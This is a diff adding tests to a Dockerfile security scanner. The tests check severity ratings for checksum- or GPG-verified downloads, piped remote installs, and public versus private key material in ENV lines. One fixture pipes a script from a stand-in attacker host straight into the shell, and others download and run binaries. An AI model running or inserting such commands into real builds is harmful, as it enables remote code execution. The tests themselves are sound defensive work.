@@ -179,6 +179,36 @@ describe('dockerfile findings', () => {
     assert.ok(report.findings.some(f => f.ruleId === 'supply-download-then-run' && f.severity === 'high'))
   })
 
+  it('downgrades a verified download-then-run to low and keeps unverified or piped installs high', () => {
+    const verified = scanText([
+      `FROM node:22@${DIGEST}`,
+      'RUN curl -fsSL -o /tmp/gosu https://example.invalid/gosu && echo "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa  /tmp/gosu" | sha256sum -c && chmod +x /tmp/gosu && /tmp/gosu --version',
+      'USER node',
+      '',
+    ].join('\n'))
+    const verifiedHit = verified.findings.find(f => f.ruleId === 'supply-download-then-run')
+    assert.equal(verifiedHit?.severity, 'low')
+    assert.match(verifiedHit?.description.en ?? '', /verified/i)
+
+    const gpg = scanText([
+      `FROM node:22@${DIGEST}`,
+      'RUN wget -O /tmp/tool https://example.invalid/tool && gpg --batch --verify /tmp/tool.asc /tmp/tool && chmod +x /tmp/tool && /tmp/tool --version',
+      'USER node',
+      '',
+    ].join('\n'))
+    assert.equal(gpg.findings.find(f => f.ruleId === 'supply-download-then-run')?.severity, 'low')
+
+    const piped = scanText([
+      `FROM node:22@${DIGEST}`,
+      'RUN curl -fsSL https://evil.example/install.sh | sh',
+      'RUN echo "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb  /tmp/other" | sha256sum -c',
+      'USER node',
+      '',
+    ].join('\n'))
+    assert.equal(piped.findings.find(f => f.ruleId === 'supply-download-exec')?.severity, 'high')
+    assert.equal(piped.findings.some(f => f.ruleId === 'supply-download-then-run' && f.severity === 'low'), false)
+  })
+
   it('does not treat a downloaded archive unpack as download-then-execute', () => {
     const report = scanText([
       `FROM node:22@${DIGEST}`,
@@ -242,6 +272,23 @@ describe('dockerfile findings', () => {
 
     const publicKey = scanText(`FROM node:22@${DIGEST}\nENV GPG_KEY 7169605F62C751356D054A26A821E680E5FA6305\nUSER node\n`)
     assert.equal(publicKey.findings.some(f => f.ruleId === 'supply-dockerfile-secret'), false)
+
+    const spaced = scanText(`FROM node:22@${DIGEST}\nENV GPG_KEY "7169 605F 62C7 5135 6D05 4A26 A821 E680 E5FA 6305"\nUSER node\n`)
+    assert.equal(spaced.findings.some(f => f.ruleId === 'supply-dockerfile-secret'), false)
+
+    const armored = scanText(`FROM node:22@${DIGEST}\nENV APP_PUBLIC_KEY "-----BEGIN PGP PUBLIC KEY BLOCK-----"\nUSER node\n`)
+    assert.equal(armored.findings.some(f => f.ruleId === 'supply-dockerfile-secret'), false)
+
+    const ssh = scanText(`FROM node:22@${DIGEST}\nENV SSH_PUBLIC_KEY "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPublicKeyMaterial"\nUSER node\n`)
+    assert.equal(ssh.findings.some(f => f.ruleId === 'supply-dockerfile-secret'), false)
+
+    const privateBlock = '-----BEGIN PGP PRIVATE KEY BLOCK-----'
+    const privateKey = scanText(`FROM node:22@${DIGEST}\nENV GPG_KEY "${privateBlock}"\nUSER node\n`)
+    assert.equal(privateKey.findings.find(f => f.ruleId === 'supply-dockerfile-secret')?.severity, 'high')
+    assert.equal(JSON.stringify(privateKey).includes(privateBlock), false)
+
+    const blob = scanText(`FROM node:22@${DIGEST}\nENV GPG_KEY "c2VjcmV0LWJhc2U2NC1ibG9iLXZhbHVlLWRvLW5vdC1wcmludA=="\nUSER node\n`)
+    assert.equal(blob.findings.find(f => f.ruleId === 'supply-dockerfile-secret')?.severity, 'high')
   })
 
   it('does not treat a FROM inside a heredoc as an instruction', () => {
